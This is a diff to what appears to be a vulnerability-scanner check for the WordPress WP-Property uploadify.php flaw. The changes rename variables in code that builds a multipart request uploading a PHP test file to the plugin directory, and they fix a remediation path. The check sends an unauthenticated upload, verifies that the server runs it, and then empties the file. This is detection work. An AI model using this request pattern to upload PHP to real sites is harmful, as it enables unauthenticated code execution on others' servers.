@@ -65,10 +65,10 @@ steps:
     code: |
       let folder = dir + "/wp-content/plugins/wp-property/third-party/uploadify/";
       let part = |content| "--" + sc.boundary + "\r\nContent-Disposition: form-data; name=\"Filedata\"; filename=\"" + sc.file + "\";\r\nContent-Type: application/octet-stream\r\n\r\n" + content + "\r\n--" + sc.boundary + "\r\nContent-Disposition: form-data; name=\"folder\"\r\n\r\n" + folder + "\r\n--" + sc.boundary + "--\r\n";
-      let up = part.call(sc.code);
-      let clean = part.call("");
-      #{ up_req: "Content-Length: " + up.len() + "\r\n\r\n" + up,
-         clean_req: "Content-Length: " + clean.len() + "\r\n\r\n" + clean }
+      let up_body = part.call(sc.code);
+      let clean_body = part.call("");
+      #{ up_req: "Content-Length: " + up_body.len() + "\r\n\r\n" + up_body,
+         clean_req: "Content-Length: " + clean_body.len() + "\r\n\r\n" + clean_body }
 
   - id: upload
     action: tcp_connect
@@ -114,7 +114,7 @@ steps:
       finding:
         title: "WordPress WP-Property uploadify.php unauthenticated upload and PHP code execution"
         description: "A PHP file uploaded to the WP-Property uploadify.php script without any login was served and run from the plugin directory, and the reply returned the product of two random numbers computed by the server: arbitrary PHP can be uploaded and run. The uploaded test file was overwritten with empty content afterwards."
-        remediation: "Remove or update the WP-Property plugin, and delete leftover files from the plupload/examples/plugin directory."
+        remediation: "Remove or update the WP-Property plugin, and delete leftover files from wp-content/plugins/wp-property/third-party/uploadify/."
         confidence_delta: 0.65
         qod: 97
         evidence: "POST {{dir}}/wp-content/plugins/wp-property/third-party/uploadify/uploadify.php stored an upload, and GET {{dir}}/wp-content/plugins/wp-property/third-party/uploadify/{{sc.file}} returned {{sc.want}}"
